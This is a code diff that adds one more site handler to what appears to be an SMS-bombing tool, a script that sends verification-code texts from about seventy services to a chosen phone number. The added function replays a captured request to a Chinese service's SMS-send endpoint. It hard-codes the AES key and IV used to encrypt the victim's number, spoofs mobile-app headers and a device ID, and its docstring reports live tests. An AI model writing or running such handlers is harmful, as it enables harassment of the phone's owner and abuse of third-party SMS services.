@@ -4827,4 +4827,145 @@ def cremomo(tab, browser, phone, dry_run=True):
     return None
 
 
-FUNCTIONS = [xunjie, shuidi, solarbe, chem17, yolanda, eheren, eqxiu, acadsoc, draw, douban, henhuo, hujiang, cctalk, neteasecg, juhe, tanwan, qzrc, muchong, jiemo, danke, jiuwei, ixingoo, hypergryph, jihuanshe, hulian120, yinghecloud, hosian, iskytrip, starrypro, gdccdz, ycfwcx, maogp, gaodun, jinnuodai, touker, guominpension, daoran, sxweiyong, vqiot, gzjingzhen, daojia, loncin, taichangwang, magneton, cqjjb, henankejia, qdjk, qmbabys, doctorbella, chuangyinzi, tangke2023, robopoet, hhsyl, linqi, isignet, weapp91160, jiliguala, kuaishou, duodian, budingscan, zubajiezuhao, yaofangwang, ps818, caiyun, bg84185858, echoic, dianjixinli, xingzhits, mokatech, cremomo]
+def caizhidao(tab, browser, phone, dry_run=True):
+    """258 caizhidao（ngssa.caizidao.com.cn）——来自 GitHub LIuBaiDATA/data sub_2.py 的 send_caizhidao 捕获重放
+
+    2026-12-26 实测（随机 138 手机号 + 非法号 12345 双测）：
+      POST https://ngssa.caizidao.com.cn/ngssa/api/auth/sms/v1/send
+        json: {"mobile": "<AES-192-CBC(phone) 的 base64>", "type": "0"}
+        headers: x-device-id / x-device-type: adr / x-app-version: 2.0.48
+        -> {"timestamp":"…","code":1000,"serviceCode":1001,"message":"请求成功","status":"1000",…}   # 成功
+      非法号 12345 -> {"code":2001,"message":"手机号格式不正确",…}
+
+    phone 需 AES-192-CBC（PKCS7，key/iv 见下）加密后 base64 传入 mobile；
+    这里用纯 Python AES 实现（不依赖 pycryptodome，云端 runner 也可跑）。
+    成功判定：code == 1000 且 message == '请求成功'。
+    """
+    try:
+        import requests
+        import base64
+    except Exception as e:
+        logger.info(f'caizhidao失败：缺少依赖（{e}）')
+        return None
+
+    SBOX = [
+        0x63,0x7c,0x77,0x7b,0xf2,0x6b,0x6f,0xc5,0x30,0x01,0x67,0x2b,0xfe,0xd7,0xab,0x76,
+        0xca,0x82,0xc9,0x7d,0xfa,0x59,0x47,0xf0,0xad,0xd4,0xa2,0xaf,0x9c,0xa4,0x72,0xc0,
+        0xb7,0xfd,0x93,0x26,0x36,0x3f,0xf7,0xcc,0x34,0xa5,0xe5,0xf1,0x71,0xd8,0x31,0x15,
+        0x04,0xc7,0x23,0xc3,0x18,0x96,0x05,0x9a,0x07,0x12,0x80,0xe2,0xeb,0x27,0xb2,0x75,
+        0x09,0x83,0x2c,0x1a,0x1b,0x6e,0x5a,0xa0,0x52,0x3b,0xd6,0xb3,0x29,0xe3,0x2f,0x84,
+        0x53,0xd1,0x00,0xed,0x20,0xfc,0xb1,0x5b,0x6a,0xcb,0xbe,0x39,0x4a,0x4c,0x58,0xcf,
+        0xd0,0xef,0xaa,0xfb,0x43,0x4d,0x33,0x85,0x45,0xf9,0x02,0x7f,0x50,0x3c,0x9f,0xa8,
+        0x51,0xa3,0x40,0x8f,0x92,0x9d,0x38,0xf5,0xbc,0xb6,0xda,0x21,0x10,0xff,0xf3,0xd2,
+        0xcd,0x0c,0x13,0xec,0x5f,0x97,0x44,0x17,0xc4,0xa7,0x7e,0x3d,0x64,0x5d,0x19,0x73,
+        0x60,0x81,0x4f,0xdc,0x22,0x2a,0x90,0x88,0x46,0xee,0xb8,0x14,0xde,0x5e,0x0b,0xdb,
+        0xe0,0x32,0x3a,0x0a,0x49,0x06,0x24,0x5c,0xc2,0xd3,0xac,0x62,0x91,0x95,0xe4,0x79,
+        0xe7,0xc8,0x37,0x6d,0x8d,0xd5,0x4e,0xa9,0x6c,0x56,0xf4,0xea,0x65,0x7a,0xae,0x08,
+        0xba,0x78,0x25,0x2e,0x1c,0xa6,0xb4,0xc6,0xe8,0xdd,0x74,0x1f,0x4b,0xbd,0x8b,0x8a,
+        0x70,0x3e,0xb5,0x66,0x48,0x03,0xf6,0x0e,0x61,0x35,0x57,0xb9,0x86,0xc1,0x1d,0x9e,
+        0xe1,0xf8,0x98,0x11,0x69,0xd9,0x8e,0x94,0x9b,0x1e,0x87,0xe9,0xce,0x55,0x28,0xdf,
+        0x8c,0xa1,0x89,0x0d,0xbf,0xe6,0x42,0x68,0x41,0x99,0x2d,0x0f,0xb0,0x54,0xbb,0x16,
+    ]
+    RCON = [0x00,0x01,0x02,0x04,0x08,0x10,0x20,0x40,0x80,0x1b,0x36]
+
+    def _xtime(a):
+        a <<= 1
+        if a & 0x100:
+            a = (a ^ 0x1b) & 0xff
+        return a
+
+    def _expand(key):
+        nk = len(key) // 4
+        nr = nk + 6
+        w = [list(key[i:i + 4]) for i in range(0, len(key), 4)]
+        for i in range(nk, 4 * (nr + 1)):
+            t = list(w[i - 1])
+            if i % nk == 0:
+                t = t[1:] + t[:1]
+                t = [SBOX[b] for b in t]
+                t[0] ^= RCON[i // nk]
+            elif nk > 6 and i % nk == 4:
+                t = [SBOX[b] for b in t]
+            w.append([w[i - nk][j] ^ t[j] for j in range(4)])
+        return w
+
+    def _enc_block(block, w, nr):
+        s = list(block)
+        for i in range(16):
+            s[i] ^= w[i // 4][i % 4]
+        for rnd in range(1, nr + 1):
+            s = [SBOX[b] for b in s]
+            s2 = s[:]
+            for r in range(1, 4):
+                for c in range(4):
+                    s2[4 * c + r] = s[4 * ((c + r) % 4) + r]
+            s = s2
+            if rnd != nr:
+                s3 = s[:]
+                for c in range(4):
+                    a0, a1, a2, a3 = s[4 * c], s[4 * c + 1], s[4 * c + 2], s[4 * c + 3]
+                    s3[4 * c] = _xtime(a0) ^ (_xtime(a1) ^ a1) ^ a2 ^ a3
+                    s3[4 * c + 1] = a0 ^ _xtime(a1) ^ (_xtime(a2) ^ a2) ^ a3
+                    s3[4 * c + 2] = a0 ^ a1 ^ _xtime(a2) ^ (_xtime(a3) ^ a3)
+                    s3[4 * c + 3] = (_xtime(a0) ^ a0) ^ a1 ^ a2 ^ _xtime(a3)
+                s = s3
+            for i in range(16):
+                s[i] ^= w[4 * rnd + i // 4][i % 4]
+        return bytes(s)
+
+    def _enc(text):
+        key = bytes.fromhex('4d6b6753484b4f594370346a374f614c2b426b42384f6455')
+        iv = bytes.fromhex('65577734616e706b5a54423662336335')
+        data = text.encode('ascii')
+        padn = 16 - len(data) % 16
+        data = data + bytes([padn]) * padn
+        w = _expand(key)
+        nr = len(w) // 4 - 1
+        out = b''
+        prev = iv
+        for i in range(0, len(data), 16):
+            blk = bytes(a ^ b for a, b in zip(data[i:i + 16], prev))
+            e = _enc_block(blk, w, nr)
+            out += e
+            prev = e
+        return base64.b64encode(out).decode()
+
+    s = requests.Session()
+    s.trust_env = False
+    s.proxies = {}
+    s.headers.update({
+        'User-Agent': 'Mozilla/5.0 (Linux; Android 16; PKW110 Build/BP2A.250605.015; wv) AppleWebKit/537.36 (KHTML, like Gecko) Version/4.0 Chrome/138.0.7204.179 Mobile Safari/537.36 uni-app Html5Plus/1.0',
+        'Content-Type': 'application/json',
+        'x-device-id': '9938ba09309274d5e802bc4ad97ce979b',
+        'x-device-type': 'adr',
+        'x-app-version': '2.0.48',
+    })
+
+    if dry_run:
+        try:
+            r = s.get('https://ngssa.caizidao.com.cn/', timeout=10)
+            logger.info(f'caizhidao dry-run 通过（站点连通 HTTP {r.status_code}）')
+        except Exception as e:
+            logger.info(f'caizhidao dry-run：连通性检查异常 {e}')
+        return None
+
+    try:
+        r = s.post('https://ngssa.caizidao.com.cn/ngssa/api/auth/sms/v1/send',
+                   json={'mobile': _enc(str(phone)), 'type': '0'}, timeout=15)
+        body = r.text
+    except Exception as e:
+        logger.info(f'caizhidao失败：请求异常 {e}')
+        return None
+
+    logger.info(f'----caizhidao{mask_phone(phone)}----：{body[:200]}')
+    try:
+        j = r.json()
+    except Exception:
+        return None
+    if j.get('code') == 1000 and j.get('message') == '请求成功':
+        return body
+    logger.info(f'caizhidao失败：{j.get("message") or str(j)[:120]}')
+    return None
+
+
+FUNCTIONS = [xunjie, shuidi, solarbe, chem17, yolanda, eheren, eqxiu, acadsoc, draw, douban, henhuo, hujiang, cctalk, neteasecg, juhe, tanwan, qzrc, muchong, jiemo, danke, jiuwei, ixingoo, hypergryph, jihuanshe, hulian120, yinghecloud, hosian, iskytrip, starrypro, gdccdz, ycfwcx, maogp, gaodun, jinnuodai, touker, guominpension, daoran, sxweiyong, vqiot, gzjingzhen, daojia, loncin, taichangwang, magneton, cqjjb, henankejia, qdjk, qmbabys, doctorbella, chuangyinzi, tangke2023, robopoet, hhsyl, linqi, isignet, weapp91160, jiliguala, kuaishou, duodian, budingscan, zubajiezuhao, yaofangwang, ps818, caiyun, bg84185858, echoic, dianjixinli, xingzhits, mokatech, cremomo, caizhidao]
